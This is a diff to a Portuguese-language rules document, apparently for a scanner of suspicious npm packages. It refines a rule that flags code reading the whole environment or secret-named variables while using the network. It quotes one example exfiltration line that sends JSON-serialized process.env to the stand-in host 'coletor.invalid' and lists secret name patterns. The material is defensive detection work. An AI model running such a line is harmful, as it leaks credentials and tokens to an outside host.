@@ -211,7 +211,7 @@ Sinais fracos sozinhos, que somam com os outros.
 **25 pontos.** No mesmo arquivo: lê `process.env` inteiro, ou variáveis com nome de segredo (`*_TOKEN`, `*_KEY`, `NPM_*`, `AWS_*`, `GITHUB*`), **e** usa rede.
 
 - **Exemplo:** `https.request({ host: "coletor.invalid" }).end(JSON.stringify(process.env))`.
-- **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API. Ler uma variável escolhida em tempo de execução (`process.env[nome]`, como o axios faz com `HTTP_PROXY`) só conta se o arquivo também cita um nome de segredo, como `"NPM_TOKEN"`.
+- **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API. Ler uma variável escolhida em tempo de execução (`process.env[nome]`, como o axios faz com `HTTP_PROXY`) só conta se o arquivo também cita um nome de segredo, como `"NPM_TOKEN"`. O mesmo vale para uma constante que guarda o `process.env` só para ler variáveis (`const env = process.env; return env[nome]`, no axios 1.22); copiar, serializar, percorrer ou passar adiante essa constante continua contando como o objeto inteiro.
 - **O que fazer:** veja quais variáveis são lidas e para onde vão. Mandar o ambiente inteiro para fora nunca é legítimo.
 
 ### `exfil-endpoint`
